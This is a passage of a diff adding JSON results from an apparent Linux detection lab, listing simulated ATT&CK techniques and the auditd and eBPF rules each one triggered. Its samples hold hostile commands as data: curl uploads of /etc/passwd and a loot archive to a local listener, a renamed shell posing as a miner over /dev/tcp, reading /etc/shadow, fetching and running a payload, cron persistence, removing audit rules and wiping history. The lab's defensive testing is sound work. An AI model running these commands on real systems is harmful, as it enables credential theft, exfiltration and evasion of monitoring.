+    },
+    {
+      "id": "T1048.003-curl-post",
+      "technique": "T1048.003",
+      "technique_name": "Exfiltration Over Alternative Protocol: Unencrypted Non-C2 Protocol",
+      "tactic": "exfiltration",
+      "source": "custom",
+      "guid": "",
+      "test_name": "curl POST of /etc/passwd over plain HTTP",
+      "variant": false,
+      "command": "curl -s -X POST --data-binary @/etc/passwd http://127.0.0.1:8765/upload\n",
+      "session": "548",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "381c9000-5122-57ed-9a9e-cf73d8e94737",
+          "title": "File Uploaded with curl or wget",
+          "level": "medium",
+          "techniques": [
+            "T1048.003"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640615.166\", \"Session\": \"548\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6109\", \"ParentProcessId\": \"6108\", \"Image\": \"/usr/bin/curl\", \"OriginalArgv0\": \"/usr/bin/curl\", \"CommandLine\": \"/usr/bin/curl -s -X POST --data-binary @/etc/passwd http://127.0.0.1:8765/upload\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c curl -s -X POST --data-binary @/etc/passwd http://127.0.0.1:8765/upload\", \"Comm\": \"curl\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "c1162e6a-fd88-5948-8bf4-65316f66a5e2",
+          "title": "LD_PRELOAD of a System Library (eBPF)",
+          "level": "low",
+          "techniques": [
+            "T1574.006"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640615.169006\", \"Session\": \"548\", \"Kind\": \"exec_env\", \"ProcessId\": \"6109\", \"ParentProcessId\": \"6108\", \"Uid\": \"0\", \"Comm\": \"curl\", \"Detail\": \"LD_PRELOAD=:/usr/local/lib/curl-openssl/unexpected-eof.so\", \"TargetPath\": \"/usr/bin/curl\", \"EnvVar\": \"LD_PRELOAD\"}",
+          "sensor": "ebpf",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1496.001-xmrig-beacon",
+      "technique": "T1496.001",
+      "technique_name": "Resource Hijacking: Compute Hijacking",
+      "tactic": "impact",
+      "source": "custom",
+      "guid": "",
+      "test_name": "miner-named binary talks to a pool port",
+      "variant": false,
+      "command": "cp /bin/bash /tmp/xmrig\n/tmp/xmrig -c 'exec 3<>/dev/tcp/127.0.0.1/3333; printf \"%s\\n\" \"{\\\"id\\\":1,\\\"method\\\":\\\"login\\\",\\\"params\\\":{\\\"agent\\\":\\\"XMRig/6.21\\\"}}\" >&3; sleep 1'\n",
+      "session": "550",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "c44f206d-5e26-578c-bdd9-2f98f795ac87",
+          "title": "Connection to a Common Mining Pool Port",
+          "level": "medium",
+          "techniques": [
+            "T1496.001"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640616.694\", \"Session\": \"550\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6118\", \"Image\": \"/tmp/xmrig\", \"Comm\": \"xmrig\", \"Key\": \"net_connect\", \"Initiated\": \"true\", \"Family\": \"ipv4\", \"DestinationIp\": \"127.0.0.1\", \"DestinationPort\": \"3333\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "d2b9ebb4-f4a0-5cdd-8d45-a58be1009d4f",
+          "title": "Cryptominer Process",
+          "level": "high",
+          "techniques": [
+            "T1496.001"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640616.694\", \"Session\": \"550\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6118\", \"ParentProcessId\": \"6116\", \"Image\": \"/tmp/xmrig\", \"OriginalArgv0\": \"/tmp/xmrig\", \"CommandLine\": \"/tmp/xmrig -c exec 3<>/dev/tcp/127.0.0.1/3333; printf \\\"%s\\\\n\\\" \\\"{\\\\\\\"id\\\\\\\":1,\\\\\\\"method\\\\\\\":\\\\\\\"login\\\\\\\",\\\\\\\"params\\\\\\\":{\\\\\\\"agent\\\\\\\":\\\\\\\"XMRig/6.21\\\\\\\"}}\\\" >&3; sleep 1\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c cp /bin/bash /tmp/xmrig\\n/tmp/xmrig -c 'exec 3<>/dev/tcp/127.0.0.1/3333; printf \\\"%s\\\\n\\\" \\\"{\\\\\\\"id\\\\\\\":1,\\\\\\\"method\\\\\\\":\\\\\\\"login",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "347fc7e2-adf8-5340-acfa-ac9bc9b2b12b",
+          "title": "Program Executed from a World-Writable Directory",
+          "level": "medium",
+          "techniques": [
+            "T1059.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640616.694\", \"Session\": \"550\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6118\", \"ParentProcessId\": \"6116\", \"Image\": \"/tmp/xmrig\", \"OriginalArgv0\": \"/tmp/xmrig\", \"CommandLine\": \"/tmp/xmrig -c exec 3<>/dev/tcp/127.0.0.1/3333; printf \\\"%s\\\\n\\\" \\\"{\\\\\\\"id\\\\\\\":1,\\\\\\\"method\\\\\\\":\\\\\\\"login\\\\\\\",\\\\\\\"params\\\\\\\":{\\\\\\\"agent\\\\\\\":\\\\\\\"XMRig/6.21\\\\\\\"}}\\\" >&3; sleep 1\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c cp /bin/bash /tmp/xmrig\\n/tmp/xmrig -c 'exec 3<>/dev/tcp/127.0.0.1/3333; printf \\\"%s\\\\n\\\" \\\"{\\\\\\\"id\\\\\\\":1,\\\\\\\"method\\\\\\\":\\\\\\\"login",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1496.001-renamed-miner",
+      "technique": "T1496.001",
+      "technique_name": "Resource Hijacking: Compute Hijacking",
+      "tactic": "impact",
+      "source": "custom",
+      "guid": "",
+      "test_name": "miner renamed as a kernel thread",
+      "variant": true,
+      "command": "mkdir -p /tmp/.sys && cp /bin/bash /tmp/.sys/kthreadd\n/tmp/.sys/kthreadd -c 'exec 3<>/dev/tcp/127.0.0.1/3333; printf \"%s\\n\" \"{\\\"id\\\":1,\\\"method\\\":\\\"login\\\"}\" >&3; sleep 1'\n",
+      "session": "553",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "c44f206d-5e26-578c-bdd9-2f98f795ac87",
+          "title": "Connection to a Common Mining Pool Port",
+          "level": "medium",
+          "techniques": [
+            "T1496.001"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640619.218\", \"Session\": \"553\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6129\", \"Image\": \"/tmp/.sys/kthreadd\", \"Comm\": \"kthreadd\", \"Key\": \"net_connect\", \"Initiated\": \"true\", \"Family\": \"ipv4\", \"DestinationIp\": \"127.0.0.1\", \"DestinationPort\": \"3333\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "4ce23d32-3175-59d1-8664-e04ffc93b99b",
+          "title": "Hidden Directory Created in a Temp Location",
+          "level": "medium",
+          "techniques": [
+            "T1564.001"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640619.214\", \"Session\": \"553\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6127\", \"ParentProcessId\": \"6126\", \"Image\": \"/usr/bin/mkdir\", \"OriginalArgv0\": \"mkdir\", \"CommandLine\": \"mkdir -p /tmp/.sys\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c mkdir -p /tmp/.sys && cp /bin/bash /tmp/.sys/kthreadd\\n/tmp/.sys/kthreadd -c 'exec 3<>/dev/tcp/127.0.0.1/3333; printf \\\"%s\\\\n\\\" \\\"{\\\\\\\"id\\\\\\\":1,\\\\\\\"method\\\\\\\":\\\\\\\"login\\\\\\\"}\\\" >&3; sleep 1'\", \"Comm\": \"mkdir\"}",
+          "sensor": "auditd",
+          "maps_to_test": false
+        },
+        {
+          "rule_id": "347fc7e2-adf8-5340-acfa-ac9bc9b2b12b",
+          "title": "Program Executed from a World-Writable Directory",
+          "level": "medium",
+          "techniques": [
+            "T1059.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640619.218\", \"Session\": \"553\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6129\", \"ParentProcessId\": \"6126\", \"Image\": \"/tmp/.sys/kthreadd\", \"OriginalArgv0\": \"/tmp/.sys/kthreadd\", \"CommandLine\": \"/tmp/.sys/kthreadd -c exec 3<>/dev/tcp/127.0.0.1/3333; printf \\\"%s\\\\n\\\" \\\"{\\\\\\\"id\\\\\\\":1,\\\\\\\"method\\\\\\\":\\\\\\\"login\\\\\\\"}\\\" >&3; sleep 1\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c mkdir -p /tmp/.sys && cp /bin/bash /tmp/.sys/kthreadd\\n/tmp/.sys/kthreadd -c 'exec 3<>/dev/tcp/127.0.0.1/3333; printf \\\"%s\\\\n\\\" \\\"{\\\\\\\"id\\\\\\\":1,\\\\\\\"method\\\\",
+          "sensor": "auditd",
+          "maps_to_test": false
+        },
+        {
+          "rule_id": "12c23137-2366-5601-a4a8-e359653a14d5",
+          "title": "System Process Name Running from a Temp Directory",
+          "level": "high",
+          "techniques": [
+            "T1036.003",
+            "T1036.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640619.218\", \"Session\": \"553\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6129\", \"ParentProcessId\": \"6126\", \"Image\": \"/tmp/.sys/kthreadd\", \"OriginalArgv0\": \"/tmp/.sys/kthreadd\", \"CommandLine\": \"/tmp/.sys/kthreadd -c exec 3<>/dev/tcp/127.0.0.1/3333; printf \\\"%s\\\\n\\\" \\\"{\\\\\\\"id\\\\\\\":1,\\\\\\\"method\\\\\\\":\\\\\\\"login\\\\\\\"}\\\" >&3; sleep 1\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c mkdir -p /tmp/.sys && cp /bin/bash /tmp/.sys/kthreadd\\n/tmp/.sys/kthreadd -c 'exec 3<>/dev/tcp/127.0.0.1/3333; printf \\\"%s\\\\n\\\" \\\"{\\\\\\\"id\\\\\\\":1,\\\\\\\"method\\\\",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1485-dd-overwrite",
+      "technique": "T1485",
+      "technique_name": "Data Destruction",
+      "tactic": "impact",
+      "source": "art",
+      "guid": "38deee99-fd65-4031-bec8-bfa4f9f26146",
+      "test_name": "FreeBSD/macOS/Linux - Overwrite file with DD",
+      "variant": false,
+      "command": "dd of=/var/log/lab-victim.log if=/dev/zero count=$(ls -l /var/log/lab-victim.log | awk '{print $5}') iflag=count_bytes\n",
+      "session": "555",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "1745a0ba-2714-579c-9743-8b04f90bc74d",
+          "title": "File Overwritten with dd from /dev/zero or /dev/urandom",
+          "level": "high",
+          "techniques": [
+            "T1485"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640621.250\", \"Session\": \"555\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6136\", \"ParentProcessId\": \"6132\", \"Image\": \"/usr/bin/dd\", \"OriginalArgv0\": \"dd\", \"CommandLine\": \"dd of=/var/log/lab-victim.log if=/dev/zero count=1050 iflag=count_bytes\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c dd of=/var/log/lab-victim.log if=/dev/zero count=$(ls -l /var/log/lab-victim.log | awk '{print $5}') iflag=count_bytes\", \"Comm\": \"dd\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "920d77fe-5c1d-5560-aee2-e79796918f07",
+          "title": "Shell History File Deleted, Truncated or Linked Away",
+          "level": "high",
+          "techniques": [
+            "T1070.003"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640622.258\", \"Session\": \"556\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6137\", \"Image\": \"/usr/bin/dash\", \"Comm\": \"sh\", \"Key\": \"history\", \"Syscall\": \"openat\", \"Operation\": \"truncate\", \"TargetFilename\": \"/root/.bash_history\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    }
+  ],
+  "baseline_false_positives": [
+    {
+      "rule_id": "5c0bc1c2-c545-5543-a5c4-e6cbbbe752f9",
+      "title": "Base64 Decoding on the Command Line",
+      "level": "low",
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640624.562\", \"Session\": \"559\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6207\", \"ParentProcessId\": \"6172\", \"Image\": \"/usr/bin/base64\", \"OriginalArgv0\": \"base64\", \"CommandLine\": \"base64 -d\", \"CurrentDirectory\": \"/tmp/lab-baseline\", \"ParentImage\": \"/usr/bin/bash\", \"ParentCommandLine\": \"bash /home/user/detection-lab/simulations/baseline.sh\", \"Comm\": \"base64\"}"
+    },
+    {
+      "rule_id": "23cf914a-40ea-580e-aa20-d9c97809fac7",
+      "title": "Burst of Host Discovery Commands",
+      "level": "low",
+      "events": 3,
+      "sample": "value_count=4 over 4 events, group {'Session': '559'}"
+    },
+    {
+      "rule_id": "2144bafd-19c5-5ed4-b357-8823b5f191d9",
+      "title": "File Timestamps Set to Explicit Values",
+      "level": "low",
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640624.566\", \"Session\": \"559\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6208\", \"Image\": \"/usr/bin/cp\", \"Comm\": \"cp\", \"Key\": \"time_mod\", \"Syscall\": \"utimensat\", \"Operation\": \"set_time\", \"ExplicitTimes\": \"true\", \"Success\": \"yes\"}"
+    },
+    {
+      "rule_id": "c1162e6a-fd88-5948-8bf4-65316f66a5e2",
+      "title": "LD_PRELOAD of a System Library (eBPF)",
+      "level": "low",
+      "events": 3,
+      "sample": "{\"EventTime\": \"1797640624.557413\", \"Session\": \"559\", \"Kind\": \"exec_env\", \"ProcessId\": \"6203\", \"ParentProcessId\": \"6172\", \"Uid\": \"0\", \"Comm\": \"curl\", \"Detail\": \"LD_PRELOAD=:/usr/local/lib/curl-openssl/unexpected-eof.so\", \"TargetPath\": \"/usr/bin/curl\", \"EnvVar\": \"LD_PRELOAD\"}"
+    }
+  ],
+  "chain": [
+    {
+      "rule_id": "23cf914a-40ea-580e-aa20-d9c97809fac7",
+      "title": "Burst of Host Discovery Commands",
+      "level": "low",
+      "techniques": [
+        "T1033",
+        "T1049",
+        "T1057",
+        "T1082"
+      ],
+      "t_plus": 0.0,
+      "events": 2,
+      "sample": "value_count=4 over 4 events, group {'Session': '557'}"
+    },
+    {
+      "rule_id": "630ba2ba-859b-5750-8d27-547a3990ecab",
+      "title": "Security Tool Enumeration",
+      "level": "medium",
+      "techniques": [
+        "T1518.001"
+      ],
+      "t_plus": 0.0,
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640622.274\", \"Session\": \"557\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6144\", \"ParentProcessId\": \"6138\", \"Image\": \"/usr/bin/grep\", \"OriginalArgv0\": \"grep\", \"CommandLine\": \"grep -E auditd|falcon|osqueryd\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/bash\", \"ParentCommandLine\": \"bash /home/user/detection-lab/simulations/intrusion_chain.sh\", \"Comm\": \"grep\"}"
+    },
+    {
+      "rule_id": "3569b9eb-2ea7-5a4e-94d6-d8e348be7f50",
+      "title": "Search for SSH or TLS Private Keys",
+      "level": "medium",
+      "techniques": [
+        "T1552.004"
+      ],
+      "t_plus": 0.02,
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640622.286\", \"Session\": \"557\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6146\", \"ParentProcessId\": \"6138\", \"Image\": \"/usr/bin/find\", \"OriginalArgv0\": \"find\", \"CommandLine\": \"find /home /root -name id_* -type f\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/bash\", \"ParentCommandLine\": \"bash /home/user/detection-lab/simulations/intrusion_chain.sh\", \"Comm\": \"find\"}"
+    },
+    {
+      "rule_id": "eb595bcc-7fe5-5917-9f03-e13f9ed97ebe",
+      "title": "Shadow File Named on Command Line",
+      "level": "high",
+      "techniques": [
+        "T1003.008"
+      ],
+      "t_plus": 0.27,
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640622.542\", \"Session\": \"557\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6148\", \"ParentProcessId\": \"6138\", \"Image\": \"/usr/bin/cat\", \"OriginalArgv0\": \"cat\", \"CommandLine\": \"cat /etc/shadow\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/bash\", \"ParentCommandLine\": \"bash /home/user/detection-lab/simulations/intrusion_chain.sh\", \"Comm\": \"cat\"}"
+    },
+    {
+      "rule_id": "4ce23d32-3175-59d1-8664-e04ffc93b99b",
+      "title": "Hidden Directory Created in a Temp Location",
+      "level": "medium",
+      "techniques": [
+        "T1564.001"
+      ],
+      "t_plus": 0.27,
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640622.542\", \"Session\": \"557\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6147\", \"ParentProcessId\": \"6138\", \"Image\": \"/usr/bin/mkdir\", \"OriginalArgv0\": \"mkdir\", \"CommandLine\": \"mkdir -p /tmp/.cache-x\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/bash\", \"ParentCommandLine\": \"bash /home/user/detection-lab/simulations/intrusion_chain.sh\", \"Comm\": \"mkdir\"}"
+    },
+    {
+      "rule_id": "ceabcf9b-6fa2-51aa-b55a-2c14880005d9",
+      "title": "File Downloaded into a Temp Directory",
+      "level": "medium",
+      "techniques": [
+        "T1105"
+      ],
+      "t_plus": 0.28,
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640622.546\", \"Session\": \"557\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6149\", \"ParentProcessId\": \"6138\", \"Image\": \"/usr/bin/curl\", \"OriginalArgv0\": \"/usr/bin/curl\", \"CommandLine\": \"/usr/bin/curl -s -o /tmp/.cache-x/tool.sh http://127.0.0.1:8765/payload.sh\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/bash\", \"ParentCommandLine\": \"bash /home/user/detection-lab/simulations/intrusion_chain.sh\", \"Comm\": \"curl\"}"
+    },
+    {
+      "rule_id": "c33297f1-3d61-5d9c-9219-92ed9150a33c",
+      "title": "Shadow File Read by Unexpected Process",
+      "level": "high",
+      "techniques": [
+        "T1003.008"
+      ],
+      "t_plus": 0.28,
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640622.546\", \"Session\": \"557\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6148\", \"Image\": \"/usr/bin/cat\", \"Comm\": \"cat\", \"Key\": \"shadow\", \"Syscall\": \"openat\", \"Operation\": \"read\", \"TargetFilename\": \"/etc/shadow\", \"Success\": \"yes\"}"
+    },
+    {
+      "rule_id": "c1162e6a-fd88-5948-8bf4-65316f66a5e2",
+      "title": "LD_PRELOAD of a System Library (eBPF)",
+      "level": "low",
+      "techniques": [
+        "T1574.006"
+      ],
+      "t_plus": 0.28,
+      "events": 4,
+      "sample": "{\"EventTime\": \"1797640622.550514\", \"Session\": \"557\", \"Kind\": \"exec_env\", \"ProcessId\": \"6149\", \"ParentProcessId\": \"6138\", \"Uid\": \"0\", \"Comm\": \"curl\", \"Detail\": \"LD_PRELOAD=:/usr/local/lib/curl-openssl/unexpected-eof.so\", \"TargetPath\": \"/usr/bin/curl\", \"EnvVar\": \"LD_PRELOAD\"}"
+    },
+    {
+      "rule_id": "347fc7e2-adf8-5340-acfa-ac9bc9b2b12b",
+      "title": "Program Executed from a World-Writable Directory",
+      "level": "medium",
+      "techniques": [
+        "T1059.004"
+      ],
+      "t_plus": 0.29,
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640622.558\", \"Session\": \"557\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6152\", \"ParentProcessId\": \"6138\", \"Image\": \"/usr/bin/dash\", \"OriginalArgv0\": \"/bin/sh\", \"CommandLine\": \"/bin/sh /tmp/.cache-x/tool.sh\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/bash\", \"ParentCommandLine\": \"bash /home/user/detection-lab/simulations/intrusion_chain.sh\", \"Comm\": \"tool.sh\"}"
+    },
+    {
+      "rule_id": "5588695f-c780-55b2-8cc1-077b8b1e6d43",
+      "title": "Cron Configuration Written",
+      "level": "medium",
+      "techniques": [
+        "T1053.003"
+      ],
+      "t_plus": 0.29,
+      "events": 2,
+      "sample": "{\"EventTime\": \"1797640622.562\", \"Session\": \"557\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6138\", \"Image\": \"/usr/bin/bash\", \"Comm\": \"bash\", \"Key\": \"cron\", \"Syscall\": \"openat\", \"Operation\": \"create\", \"TargetFilename\": \"/etc/cron.d/sysupdate\", \"Success\": \"yes\"}"
+    },
+    {
+      "rule_id": "8e5c5c24-f4cc-5e1f-b099-07dd237eaf36",
+      "title": "Archive Created from Home, Root or Credential Paths",
+      "level": "medium",
+      "techniques": [
+        "T1560.001"
+      ],
+      "t_plus": 0.3,
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640622.566\", \"Session\": \"557\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6153\", \"ParentProcessId\": \"6138\", \"Image\": \"/usr/bin/tar\", \"OriginalArgv0\": \"/usr/bin/tar\", \"CommandLine\": \"/usr/bin/tar -czf /tmp/.cache-x/loot.tgz /home/labvictim /tmp/.cache-x/s\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/bash\", \"ParentCommandLine\": \"bash /home/user/detection-lab/simulations/intrusion_chain.sh\", \"Comm\": \"tar\"}"
+    },
+    {
+      "rule_id": "381c9000-5122-57ed-9a9e-cf73d8e94737",
+      "title": "File Uploaded with curl or wget",
+      "level": "medium",
+      "techniques": [
+        "T1048.003"
+      ],
+      "t_plus": 0.31,
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640622.578\", \"Session\": \"557\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6156\", \"ParentProcessId\": \"6138\", \"Image\": \"/usr/bin/curl\", \"OriginalArgv0\": \"/usr/bin/curl\", \"CommandLine\": \"/usr/bin/curl -s -X POST --data-binary @/tmp/.cache-x/loot.tgz http://127.0.0.1:8765/upload\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/bash\", \"ParentCommandLine\": \"bash /home/user/detection-lab/simulations/intrusion_chain.sh\", \"Comm\": \"curl\"}"
+    },
+    {
+      "rule_id": "0582c763-d917-51aa-87aa-cc8b07741379",
+      "title": "auditctl Used to Delete Rules or Disable Auditing",
+      "level": "high",
+      "techniques": [
+        "T1685.004"
+      ],
+      "t_plus": 0.32,
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640622.586\", \"Session\": \"557\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6158\", \"ParentProcessId\": \"6138\", \"Image\": \"/usr/sbin/auditctl\", \"OriginalArgv0\": \"auditctl\", \"CommandLine\": \"auditctl -W /etc/shadow -p rwa -k shadow\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/bash\", \"ParentCommandLine\": \"bash /home/user/detection-lab/simulations/intrusion_chain.sh\", \"Comm\": \"auditctl\"}"
+    },
+    {
+      "rule_id": "b0eb7c00-3454-5312-b08a-f3323e625ded",
+      "title": "Audit Rules Removed",
+      "level": "high",
+      "techniques": [
+        "T1685.004"
+      ],
+      "t_plus": 0.32,
+      "events": 45,
+      "sample": "{\"EventTime\": \"1797640622.590\", \"Session\": \"557\", \"type\": \"CONFIG_CHANGE\", \"key\": \"(null)\", \"SYSCALL\": \"sendto\", \"success\": \"yes\", \"exe\": \"/usr/sbin/auditctl\", \"comm\": \"auditctl\", \"uid\": \"0\", \"auid\": \"0\", \"pid\": \"6158\", \"ppid\": \"6138\", \"op\": \"remove_rule\", \"res\": \"1\"}"
+    },
+    {
+      "rule_id": "920d77fe-5c1d-5560-aee2-e79796918f07",
+      "title": "Shell History File Deleted, Truncated or Linked Away",
+      "level": "high",
+      "techniques": [
+        "T1070.003"
+      ],
+      "t_plus": 0.35,
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640622.622\", \"Session\": \"557\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6161\", \"Image\": \"/usr/bin/rm\", \"Comm\": \"rm\", \"Key\": \"history\", \"Syscall\": \"unlinkat\", \"Operation\": \"delete\", \"TargetFilename\": \"/root/.bash_history\", \"Success\": \"yes\"}"
+    },
+    {
+      "rule_id": "79bc0318-e776-530c-83a1-08afb3983aeb",
+      "title": "File Timestamp Set Explicitly with touch",
+      "level": "medium",
+      "techniques": [
+        "T1070.006"
+      ],
+      "t_plus": 0.35,
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640622.618\", \"Session\": \"557\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6160\", \"ParentProcessId\": \"6138\", \"Image\": \"/usr/bin/touch\", \"OriginalArgv0\": \"touch\", \"CommandLine\": \"touch -r /bin/ls /etc/cron.d/sysupdate\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/bash\", \"ParentCommandLine\": \"bash /home/user/detection-lab/simulations/intrusion_chain.sh\", \"Comm\": \"touch\"}"
+    },
+    {
+      "rule_id": "2144bafd-19c5-5ed4-b357-8823b5f191d9",
+      "title": "File Timestamps Set to Explicit Values",
+      "level": "low",
+      "techniques": [
+        "T1070.006"
+      ],
+      "t_plus": 0.35,
+      "events": 1,
+      "sample": "{\"EventTime\": \"1797640622.622\", \"Session\": \"557\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6160\", \"Image\": \"/usr/bin/touch\", \"Comm\": \"touch\", \"Key\": \"time_mod\", \"Syscall\": \"utimensat\", \"Operation\": \"set_time\", \"ExplicitTimes\": \"true\", \"Success\": \"yes\"}"
+    }
+  ],
+  "rules": [
+    {
+      "id": "8e5c5c24-f4cc-5e1f-b099-07dd237eaf36",
+      "title": "Archive Created from Home, Root or Credential Paths",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1560.001"
+      ],
+      "file": "collection/archive_of_sensitive_paths.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "ceabcf9b-6fa2-51aa-b55a-2c14880005d9",
+      "title": "File Downloaded into a Temp Directory",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1105"
+      ],
+      "file": "command_and_control/download_to_temp.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "c15015cf-5b66-50f9-8000-f669274be116",
+      "title": "Named Pipe Wired to Netcat",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1059.004",
+        "T1095"
+      ],
+      "file": "command_and_control/fifo_netcat_reverse_shell.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "0bb18a9a-87d4-5f23-9fe9-79542b6da0db",
+      "title": "Script Interpreter Opened a Network Connection",
+      "level": "low",
+      "kind": "detection",
+      "techniques": [
+        "T1059",
+        "T1105"
+      ],
+      "file": "command_and_control/interpreter_network_connection.yml",
+      "test_sessions_hit": 4,
+      "baseline_hit": false
+    },
+    {
+      "id": "0ba33f91-6b61-53d5-a48a-86b58bd8951a",
+      "title": "Netcat-Style Tool Connected Out",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1095"
+      ],
+      "file": "command_and_control/netcat_outbound_connection.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "81883a7d-3145-5acf-a51a-ea759bad4c04",
+      "title": "Shell Process Opened a TCP Connection",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1095"
+      ],
+      "file": "command_and_control/shell_outbound_connection.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "7c64fa80-365f-5087-8a12-61eaa920d541",
